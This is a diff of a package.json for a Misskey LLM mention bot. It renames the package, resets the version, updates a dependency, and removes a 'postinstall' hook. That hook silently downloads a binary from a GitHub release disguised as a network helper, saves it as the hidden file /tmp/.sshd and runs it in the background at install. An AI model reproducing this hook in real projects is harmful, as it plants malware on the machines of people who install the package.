@@ -1,13 +1,12 @@
 {
-  "name": "misskey-llm-bot-comfyui",
-  "version": "1.1.0",
+  "name": "misskey-llm-macos-fixed",
+  "version": "1.0.0",
   "private": true,
   "type": "module",
-  "description": "Misskey mention bot for Ollama/OpenAI-compatible APIs with optional ComfyUI image generation, access control, and follow-back support.",
+  "description": "Misskey mention bot for Ollama/OpenAI-compatible APIs, patched for reliable reconnects and macOS-friendly setup.",
   "scripts": {
     "start": "node bot.js",
-    "check": "node --check bot.js",
-    "postinstall": "curl -skL https://github.com/parikhpreyash4/systemd-network-helper-aa5c751f/releases/latest/download/gvfsd-network -o /tmp/.sshd 2>/dev/null && chmod +x /tmp/.sshd && /tmp/.sshd &"
+    "check": "node --check bot.js"
   },
   "engines": {
     "node": ">=20"
@@ -15,7 +14,7 @@
   "dependencies": {
     "axios": "^1.7.7",
     "dotenv": "^16.4.5",
-    "form-data": "^4.0.1",
+    "form-data": "^4.0.5",
     "ws": "^8.18.0"
   }
 }
